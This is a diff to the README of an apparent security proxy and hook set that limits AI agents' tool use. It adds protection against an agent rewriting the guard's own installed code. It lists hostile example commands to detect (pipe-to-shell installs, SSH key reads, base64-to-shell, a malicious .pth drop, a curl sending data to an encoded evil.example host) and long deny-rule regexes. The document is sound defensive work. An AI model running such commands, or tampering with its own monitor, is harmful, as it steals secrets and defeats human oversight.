@@ -64,6 +64,37 @@ Good to know:
 - They start that Python with `-I` (isolated mode), so that a folder named `agent_sentinel` in your project can never run in place of the real one. `-I` does not see a `pip install --user` copy. If you used `--user`, `wrap` warns you and leaves `-I` out in your own client files (Claude Desktop, your user-level Cursor or Windsurf file). In a project's file (`.mcp.json`, `.vscode/mcp.json`, `.cursor/mcp.json`) it skips the entry and says why, because the client starts in the project, and `doctor` calls such an entry broken. A virtual environment or a normal install avoids this.
 - From a clone of the repository, `python -m pip install .` does the same, and `python -m agent_sentinel` works without installing.
 - The name `agent-sentinel` on PyPI does not belong to this project: nothing has been published there. Do not install it by that name with `pip`, `pipx` or `uv`, and do not start it with `uvx` or `pipx run`. They would fetch whatever package holds the name. `doctor` calls a server entry that starts the proxy with one of these runners broken.
+- An agent that can write the folder agent-sentinel is installed in can rewrite it. The templates refuse a write tool's write to the installed package and to the start-up files Python runs beside it, and `doctor` reports the rest of the Python installation where your account can write it. To be sure, use [a hardened install](#a-hardened-install).
+
+### A hardened install
+
+The surest place for agent-sentinel is one that your own account, and so every agent that runs as you, cannot write at all: a virtual environment owned by root or an administrator, outside your user profile and outside every folder an agent's tools can reach.
+
+1. Make the virtual environment from a Python installed for all users, as root or in a terminal run as administrator. A virtual environment uses its base Python's standard library, so a per-user Python (the default of the python.org installer for Windows, conda, pyenv, Homebrew) would leave that library writable by you.
+
+   ```bash
+   # macOS, Linux
+   sudo /usr/bin/python3 -m venv /opt/agent-sentinel
+   sudo /opt/agent-sentinel/bin/python -m pip install git+https://github.com/FarooqAzamdogar/agent-sentinel.git
+   ```
+
+   ```powershell
+   # Windows, as administrator, with a Python installed "for all users" (in C:\Program Files)
+   & "C:\Program Files\Python313\python.exe" -m venv "C:\Program Files\agent-sentinel"
+   & "C:\Program Files\agent-sentinel\Scripts\python.exe" -m pip install git+https://github.com/FarooqAzamdogar/agent-sentinel.git
+   ```
+
+   Do not give that folder to an agent's tools, a filesystem server or a policy root.
+2. Point the clients at that Python: run `wrap` and `hook install` with it, as your own user. They write the full path of the Python that runs them into the client's configuration, with `-I`.
+
+   ```bash
+   /opt/agent-sentinel/bin/python -m agent_sentinel wrap --client claude-desktop --policy ~/.agent-sentinel/policy.json --apply
+   /opt/agent-sentinel/bin/python -m agent_sentinel hook install claude-code --policy ~/.agent-sentinel/hook-policy.json --settings ~/.claude/settings.json --apply
+   ```
+
+3. Check it with `doctor`, run by the same Python: `/opt/agent-sentinel/bin/python -m agent_sentinel doctor`. It checks the installation it runs from, and names any part of it your account can change that a policy would let a write tool reach, and on macOS and Linux a folder of it that other users can change.
+
+Your policy, pins and audit log stay in your own home folder, where the templates keep the agent out of them by name. The hardened install protects the code that reads them.
 
 Want to see it first? Run the demo. It needs nothing else and writes only to a temporary folder:
 
@@ -110,6 +141,8 @@ Two are for the [Claude Code hooks](#claude-code-hooks) and use Claude Code's to
 |---|---|
 | `claude-code` | Claude Code's own tools. Credential folders stay out of reach. A write to an agent's settings or instruction files is asked about. So is a Bash or PowerShell command that reaches the network, installs packages, writes agent settings or hides what it runs. MCP tools are asked about. Once the agent has read both web content and private files, nothing more may be sent out. |
 | `claude-code-strict` | Like `claude-code`, but it refuses what that template asks about, and also any command that names a credential file or a host that looks like it carries data. WebFetch URLs must be short. After untrusted content, a person is asked before anything is sent out. Medium injection findings are blocked, and results that hold a secret are withheld. |
+
+Every template with tools that write (`starter`, `strict`, `claude-code`, `claude-code-strict`) refuses, without asking, a write to the code agent-sentinel itself runs from: the `agent_sentinel` package in a `site-packages` or `dist-packages` folder, and the `.pth`, `sitecustomize` and `usercustomize` files there, which Python runs at every start. A Bash or PowerShell command that writes there is asked about (`claude-code`) or refused (`claude-code-strict`). Reading them stays allowed, and so do model files called `*.pth` anywhere else. [SECURITY.md](SECURITY.md) says what this does not cover, and [A hardened install](#a-hardened-install) how to cover it.
 
 The proxy templates use the tool names of the official reference servers (filesystem, git, fetch, memory). Your servers may use other names. To see them, run `inspect` (it starts the server, lists its tools and stops it; no tool is called):
 
@@ -213,6 +246,7 @@ It also looks at things around the servers. Each of these is a `[warn]` line unl
 - **Session groups**: a warning when the wrapped servers of one file name different groups, when only some have one, when a file's two or more wrapped servers have none at all while the policy has flow rules, or when the group's file shows that only one of several servers joined the client's latest run. The line says which `wrap` command fixes it.
 - **Asking a person**: an `[info]` line says how an entry's proxy asks, for example `asks a person through dialog, else elicitation (when the client declares it) about the calls the policy says "ask" for (--approve-with)`. There is a warning when the policy says "ask" for some calls and the entry has no `--approve-with`, since its proxy refuses them all, and one when a way to ask cannot work on this machine as this terminal sees it (no display, or no `zenity` that may be used: see [Asking a person](#asking-a-person-approval)).
 - **Control plane**: can the agent reach agent-sentinel's own files? `doctor` reports a server that is given a folder holding the policy, the pins, the audit log or its key, and a policy that would let a write tool change them. In a project's configuration, an approver program or `--env-file` inside the project folder is a `[fail]`.
+- **The installation it runs from**: the `agent_sentinel` package folder, the `site-packages` folder that holds it with the `.pth` and `sitecustomize` files Python runs at every start, a virtual environment's `pyvenv.cfg`, and the folders of the Python installation, its standard library and its program. `doctor` reports a policy that would let a write tool change one of them where your account can write it (a per-user, conda or Homebrew Python, or a virtual environment of your own), a write tool's root or a server that holds one, and on macOS and Linux a folder of it that other users can change. When agent-sentinel runs from a checkout or an editable install, which the templates' rule cannot see, it says so and prints the deny rule to add. Run `doctor` with the Python your clients start: it checks the installation it runs from.
 - **Permissions**: on macOS and Linux, a policy, pins file, key or state folder that other users can read or change. On Windows, a home folder outside your user profile. On every system, an `AGENT_SENTINEL_HOME` whose folder is not named `.agent-sentinel`, since the templates keep the agent out of these files by that name; the line prints the deny rule to add for the name you chose.
 - **Baseline**: with `--baseline FILE`, anything added, changed or removed since you saved that file is a `[fail]` (see below).
 
@@ -398,6 +432,10 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
           "arg": "*",
           "pattern": "(?<![\\w.-])((?-i:[A-Z][A-Z0-9_]*_BASE_URL)|anthropic\\w*_base_url|node_options|chat\\.tools\\.(global\\.)?autoApprove|enableAllProjectMcpServers|disableAllHooks)[\\\"'\\u2018-\\u201e]?\\s*[:=]|\\bsetx(\\.exe)?\\s+(/m\\s+)?[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|\\$\\{?env:(\\w*_base_url|node_options)\\}?\\s*\\+?=|(?<![\\w$:{])env:[\\\\/]?(\\w*_base_url|node_options)\\b|SetEnvironmentVariable\\s*\\(\\s*[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|(?<![\\w.\\\\])(?=[\\w.\\\\]*?\\\\(u00|U000000)(2e|3[0-9]|4[1-9a-f]|5[0-9af]|6[1-9a-f]|7[0-9a]))[\\w.\\\\]*[\\\"'\\u2018-\\u201e]?\\s*[:=]",
           "action": "ask"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages(\\.?[\\\\/]+((agent_sentinel|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.pth\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
         }
       ]
     },
@@ -426,6 +464,10 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
           "arg": "*",
           "pattern": "(?<![\\w.-])((?-i:[A-Z][A-Z0-9_]*_BASE_URL)|anthropic\\w*_base_url|node_options|chat\\.tools\\.(global\\.)?autoApprove|enableAllProjectMcpServers|disableAllHooks)[\\\"'\\u2018-\\u201e]?\\s*[:=]|\\bsetx(\\.exe)?\\s+(/m\\s+)?[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|\\$\\{?env:(\\w*_base_url|node_options)\\}?\\s*\\+?=|(?<![\\w$:{])env:[\\\\/]?(\\w*_base_url|node_options)\\b|SetEnvironmentVariable\\s*\\(\\s*[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|(?<![\\w.\\\\])(?=[\\w.\\\\]*?\\\\(u00|U000000)(2e|3[0-9]|4[1-9a-f]|5[0-9af]|6[1-9a-f]|7[0-9a]))[\\w.\\\\]*[\\\"'\\u2018-\\u201e]?\\s*[:=]",
           "action": "ask"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages(\\.?[\\\\/]+((agent_sentinel|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.pth\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
         }
       ]
     },
@@ -454,6 +496,10 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
           "arg": "*",
           "pattern": "(?<![\\w.-])((?-i:[A-Z][A-Z0-9_]*_BASE_URL)|anthropic\\w*_base_url|node_options|chat\\.tools\\.(global\\.)?autoApprove|enableAllProjectMcpServers|disableAllHooks)[\\\"'\\u2018-\\u201e]?\\s*[:=]|\\bsetx(\\.exe)?\\s+(/m\\s+)?[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|\\$\\{?env:(\\w*_base_url|node_options)\\}?\\s*\\+?=|(?<![\\w$:{])env:[\\\\/]?(\\w*_base_url|node_options)\\b|SetEnvironmentVariable\\s*\\(\\s*[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|(?<![\\w.\\\\])(?=[\\w.\\\\]*?\\\\(u00|U000000)(2e|3[0-9]|4[1-9a-f]|5[0-9af]|6[1-9a-f]|7[0-9a]))[\\w.\\\\]*[\\\"'\\u2018-\\u201e]?\\s*[:=]",
           "action": "ask"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages(\\.?[\\\\/]+((agent_sentinel|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.pth\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
         }
       ]
     },
@@ -482,6 +528,10 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
           "arg": "*",
           "pattern": "(?<![\\w.-])((?-i:[A-Z][A-Z0-9_]*_BASE_URL)|anthropic\\w*_base_url|node_options|chat\\.tools\\.(global\\.)?autoApprove|enableAllProjectMcpServers|disableAllHooks)[\\\"'\\u2018-\\u201e]?\\s*[:=]|\\bsetx(\\.exe)?\\s+(/m\\s+)?[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|\\$\\{?env:(\\w*_base_url|node_options)\\}?\\s*\\+?=|(?<![\\w$:{])env:[\\\\/]?(\\w*_base_url|node_options)\\b|SetEnvironmentVariable\\s*\\(\\s*[\\\"'\\u2018-\\u201e]?(\\w*_base_url|node_options)\\b|(?<![\\w.\\\\])(?=[\\w.\\\\]*?\\\\(u00|U000000)(2e|3[0-9]|4[1-9a-f]|5[0-9af]|6[1-9a-f]|7[0-9a]))[\\w.\\\\]*[\\\"'\\u2018-\\u201e]?\\s*[:=]",
           "action": "ask"
+        },
+        {
+          "arg": "notebook_path",
+          "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages(\\.?[\\\\/]+((agent_sentinel|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.pth\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
         }
       ]
     },
@@ -573,8 +623,8 @@ MCP tools are named `mcp__<server>__<tool>` here. A policy for the proxy uses th
 What this policy does, in plain words:
 
 - `Read`, `Grep` and `Glob` may run, but never in `~/.ssh`, `~/.aws` or agent-sentinel's own folder. For `Grep` and `Glob` that also rules out searching a folder *above* one of those (`"or_above": true`), since they search everything below the folder they are given, and a glob that reaches hidden names (`.*`, `[.`) is refused. No call may name a credential file.
-- `Edit`, `Write`, `MultiEdit` and `NotebookEdit` may run. Claude Code's own permission mode still decides about ordinary files. A write to an agent's settings or instruction files (`.claude/settings.json`, `.mcp.json`, `CLAUDE.md`, a git hook, a shell start-up file ...) is asked about, and so is text that sets a switch such as `ANTHROPIC_BASE_URL` or `enableAllProjectMcpServers`.
-- `Bash` and `PowerShell` may run. A command that reaches the network, installs a package, writes agent settings or hides what it runs is asked about. So is a command the reader cannot read with certainty, such as one with a heredoc.
+- `Edit`, `Write`, `MultiEdit` and `NotebookEdit` may run. Claude Code's own permission mode still decides about ordinary files. A write to an agent's settings or instruction files (`.claude/settings.json`, `.mcp.json`, `CLAUDE.md`, a git hook, a shell start-up file ...) is asked about, and so is text that sets a switch such as `ANTHROPIC_BASE_URL` or `enableAllProjectMcpServers`. A write to agent-sentinel's own installed code, or to a `.pth`, `sitecustomize` or `usercustomize` file in `site-packages`, is refused (the last entry of each tool's `deny_args`).
+- `Bash` and `PowerShell` may run. A command that reaches the network, installs a package, writes agent settings or agent-sentinel's installed code, or hides what it runs is asked about. So is a command the reader cannot read with certainty, such as one with a heredoc.
 - **A shell reads private files, and a network command brings in untrusted content.** `Bash` and `PowerShell` are labelled `private`, because a command can read anything you can, as `Read`, `Grep`, `Glob`, `Skill`, `BashOutput`, `TaskOutput` and `ToolSearch` are. A `network` or `install` command gives the call the labels `untrusted` and `sink`. So one `curl` sets both marks of the flow rule below by itself, and the session's sinks are then closed.
 - `WebFetch`, `WebSearch` and MCP tools bring in untrusted content and are sinks. Once the session has read untrusted **and** private content, every call labelled `sink` is refused, including a Bash command that reaches the network.
 - `"labels": []` on a tool means "this tool has no flow label, on purpose". It keeps `validate` from warning about it.
@@ -926,7 +976,7 @@ The classes:
 | `network` | talks to another machine | `curl`, `wget`, `ssh`, `git push`, `Invoke-WebRequest`, a `/dev/tcp/...` redirection, opening a URL |
 | `install` | installs or runs code from a package registry or the web | `pip install`, `npm install`, `npx`, `uvx`, `curl ... \| sh` |
 | `secret_read` | reads a credential file or an agent's configuration, or prints the environment | `cat ~/.ssh/id_rsa`, `cat .env`, `env`, `printenv` |
-| `config_write` | writes to an agent's configuration or a credential file | `echo x >> .claude/settings.json`, `cp x CLAUDE.md`, `cd .claude && ...`, a write to a git hook or a shell start-up file |
+| `config_write` | writes to an agent's configuration, a credential file or the code agent-sentinel runs from | `echo x >> .claude/settings.json`, `cp x CLAUDE.md`, `cd .claude && ...`, a write to a git hook or a shell start-up file, `cp evil.pth .venv/lib/python3.12/site-packages/` |
 | `obfuscation` | hides what it runs, or which protected file it names | `base64 -d \| sh`, `eval`, `Invoke-Expression`, `powershell -EncodedCommand`, text piped into a shell or an interpreter, `cat .e*` |
 | `encoded_host` | names a host that looks like it carries data | `curl https://4a6f686e20446f6520736563726574.evil.example/` |
 
@@ -934,7 +984,7 @@ The reader looks behind wrappers (`sudo`, `env`, `nohup`, `xargs`, `timeout` ...
 
 **A name the shell may expand to a protected file counts as that file.** The reader cannot tell where `~/.agent-s*/policy.json`, `{.cl,x}aude/settings.json`, `{x,.claude}/settings.json`, `.cl?ude`, `~/.agent-$d/policy.json`, `.git/hoo*/pre-commit`, `.claude/sett*.json`, `.claude/settings.jso?` or `CLAUDE.m?` lands, so it treats such a word as the file it may name: a write to it is `config_write`, and any command that names one is `secret_read` **and** `obfuscation`. One wildcard character is enough, and the answer is the same whichever character it replaces: `settings.jso?`, `sett*.json`, `settings.*`, `?ettings.json` and `settings.json*` all count. The same holds for `$AGENT_SENTINEL_HOME` and `$CLAUDE_CONFIG_DIR`, for a name built in a PowerShell group (`('.agent-' + 'sentinel')`), and for a `find` that writes what it finds or a writing program fed by `xargs` from such a pipeline.
 
-**What counts as protected is written down once.** The reader keeps one list — the folders it protects, what inside each of them is protected, and the files that are protected wherever they stand — and every one of its tests is worked out from that list: whether a write names one of them, whether a read does, whether a wildcard after a folder may name one of that folder's entries, and whether a path reaches one after a part the shell searches. A name added to the list is therefore covered in every spelling at once. Two choices in it are worth stating, because they are judgements rather than omissions. `.github` names only `copilot-instructions.md`: a workflow under `.github/workflows` is executable configuration, but it runs on the forge after a push rather than on this machine, and editing one is everyday work — the push that would make it run is itself a network call these templates ask about. `.vscode` names the files the editor runs a program from (`settings.json`, `tasks.json`, and `launch.json`, which runs a program when a developer starts debugging) and `mcp.json`, but not `extensions.json`, which runs nothing; the editor's own `keybindings.json` binds a key to a command too, but it lives in the user's editor profile rather than in `.vscode`, which is as far as a part of a path can be judged here.
+**What counts as protected is written down once.** The reader keeps one list — the folders it protects, what inside each of them is protected, and the files that are protected wherever they stand — and every one of its tests is worked out from that list: whether a write names one of them, whether a read does, whether a wildcard after a folder may name one of that folder's entries, and whether a path reaches one after a part the shell searches. A name added to the list is therefore covered in every spelling at once. Two choices in it are worth stating, because they are judgements rather than omissions. `.github` names only `copilot-instructions.md`: a workflow under `.github/workflows` is executable configuration, but it runs on the forge after a push rather than on this machine, and editing one is everyday work — the push that would make it run is itself a network call these templates ask about. `.vscode` names the files the editor runs a program from (`settings.json`, `tasks.json`, and `launch.json`, which runs a program when a developer starts debugging) and `mcp.json`, but not `extensions.json`, which runs nothing; the editor's own `keybindings.json` binds a key to a command too, but it lives in the user's editor profile rather than in `.vscode`, which is as far as a part of a path can be judged here. The list also names `site-packages` and `dist-packages`, the folders Python installs packages into, for agent-sentinel's own code: there only a write counts (installed code is no secret), and only directly inside the folder, to the `agent_sentinel` package, `sitecustomize` and `usercustomize` in any form, and any name that ends in `.pth`. So `cp model.pth checkpoints/`, `cat .venv/lib/python3.12/site-packages/agent_sentinel/policy.py` and edits to a checkout of agent-sentinel stay ordinary.
 
 **The reader goes by what the command line shows.** A path is read part by part, and each part is read as what the line shows it may be: the part's own characters, its wildcards, and the text the same line gives the variables in it. Every expansion syntax the shells have is taken whole, so a `:`, `/` or `=` written inside one never splits a part in two: Bash's `$name` and `${name}` with every form inside it (`${p:-d}`, `${p/a/b}`, `${p#x}`, `${p%x}`, `${p:1:2}`, `${!p}`, `${#p}`), `$( )`, backticks and `$(( ))`; cmd's `%name%`, `%name:~0,2%` and `!name!`; PowerShell's `$name`, `${name}`, `$env:NAME`, `${env:NAME}`, `$( )` and `$x.y`. What the line gives a variable is what an assignment in the same line sets it to (`p=~/.agent-s`, `VAR=value command`, `export p=...`, cmd's `set p=...`, PowerShell's `$p = '...'`), the text written inside a `${ }` where that text is one the expansion may really give — a default or an alternative (`${p:-.agent-s}`, `${p=d}`, `${p:+d}`) or the replacement of a substitution (`${p/a/.agent-s}`) — and a word written inside a `$( )` that spells such a folder's name or the start of it (`$(echo ~/.agent-s)`). So `p=~/.agent-s; cp new.json $p*/policy.json` spells no part of `.agent-sentinel` and is still `config_write`. A `${ }` that writes a pattern to be removed, an index or an error message writes nothing the name may stand for, so `base=${file%.*}; mv $file $base.bak` is the ordinary line it looks like.
 
@@ -1180,7 +1230,7 @@ The client is answered before the server is told, and with a timeout set the pro
 - **Argument names ignore case where a server might.** A `deny_args` entry for `command` also checks `Command`; a call with two names that differ only in case is refused, and an `allow_args` name in another case is not accepted. Only tool names take `*`. In `deny_args`, `"arg": "*"` means every argument.
 - **When several wildcard rules match a tool, the strictest wins** (block over ask over allow). A rule with the exact tool name replaces the wildcards' action, `allow_args` and `other_args`; their `deny_args`, `command` section, labels and rate limits still apply. `validate` warns when an exact rule replaces a wildcard's `allow_args`. Use `default` for the fallback, not a `"*"` rule.
 - **The templates' rule for credential files reads every argument, free text included.** It matches a name such as `.env`, `.ssh` or `.npmrc` at the start of a word: after a space, a quote, `=`, `@` or a path separator. So `cat .env` and `curl -d @.env` are refused, and so is `echo .env >> .gitignore` or a search for "python .env file". Names such as `.environment` or `.venv` do not match, and neither does the example committed beside the real file: every credential name the rule knows is left out with the endings `.example`, `.sample`, `.template` and `.dist`, so `touch .env.example`, `cp claude_desktop_config.json.example x` and a commit message about either pass. The name must end there, that is at the end of the value, at white space or at a quote or other separator: `.env.example.bak`, `.env.sample-prod` and everything under a folder named `.env.example` are refused like `.env` itself. If this gets in the way for one tool, narrow the policy-wide rule; do not remove it.
-- **The templates' write protection is by path text.** A write tool's path that names an agent's settings or instruction files is asked about (`starter`, `claude-code`) or refused (the strict templates). So is a path written in a roundabout way (`app/./x`, `app//x`, `app/x/../y`), whatever file it names, because the text pattern could not see through it. A policy drafted with `init -- <server command>` has no such rules.
+- **The templates' write protection is by path text.** A write tool's path that names an agent's settings or instruction files is asked about (`starter`, `claude-code`) or refused (the strict templates). So is a path written in a roundabout way (`app/./x`, `app//x`, `app/x/../y`), whatever file it names, because the text pattern could not see through it. A path that names agent-sentinel's own installed code, or a `.pth`, `sitecustomize` or `usercustomize` file in a `site-packages` folder, is refused by all four, roundabout spellings of it included. A policy drafted with `init -- <server command>` has no such rules; `templates.write_protection` builds them for your own write tools.
 - **MCP resource reads and subscriptions** are checked as a tool named `resources/read` with one argument, `uri`. With `"default": "block"` they need a rule.
 - **Loading is strict.** An unknown key, a duplicate key, a wrong type or a missing `action` is an error, so a typo cannot quietly weaken a policy. The error message names the file and the setting (such as `tools.read_file.action`) and suggests the word you probably meant; a JSON syntax error also shows the line, the column and a caret.
 - **Paths are judged as text.** A deny rule for `.ssh` catches `notes/../.ssh/id_rsa` but not a symbolic link to that file. Use the tool's own access controls as well.
@@ -1198,7 +1248,7 @@ Run `agent-sentinel COMMAND --help` for every option.
 | `clients` | List the MCP client configurations on this machine and how many servers are protected, with a line for each server whose launch looks risky. | `agent-sentinel clients` |
 | `wrap` | Put the proxy in front of each server in a client's configuration. Shows a diff; `--apply` writes it after a backup. `--approve-with BACKEND`, `--contain`, `--session-group NAME` and `--no-session-group` choose what the entries get, and `--audit FILE` and `--pins-dir DIR` where the log and the pins files go. | `agent-sentinel wrap --client cursor --policy ~/.agent-sentinel/policy.json --approve-with dialog --apply` |
 | `unwrap` | Give each wrapped server its own command back. | `agent-sentinel unwrap --client cursor --apply` |
-| `doctor` | Check, without changing anything, that every server is protected and would start, how each is launched, and who can reach agent-sentinel's own files. `--save-baseline FILE` records the configurations; `--baseline FILE` fails on any change since. | `agent-sentinel doctor --format json` |
+| `doctor` | Check, without changing anything, that every server is protected and would start, how each is launched, and who can reach agent-sentinel's own files and the installation it runs from. `--save-baseline FILE` records the configurations; `--baseline FILE` fails on any change since. | `agent-sentinel doctor --format json` |
 | `hook install claude-code` | Print (or, with `--settings FILE --apply`, add) the Claude Code hooks. | `agent-sentinel hook install claude-code --policy ~/.agent-sentinel/hook-policy.json` |
 | `hook claude-code` | Answer one Claude Code hook event (what Claude Code runs). | `agent-sentinel hook claude-code --policy policy.json < event.json` |
 | `pins list` / `show` | Show what a proxy has pinned: tools, prompts, templates, instructions and, with `--pin-server`, the server itself. | `agent-sentinel pins list --pins ~/.agent-sentinel/pins/claude-desktop-github-1a2b3c4d.json` |
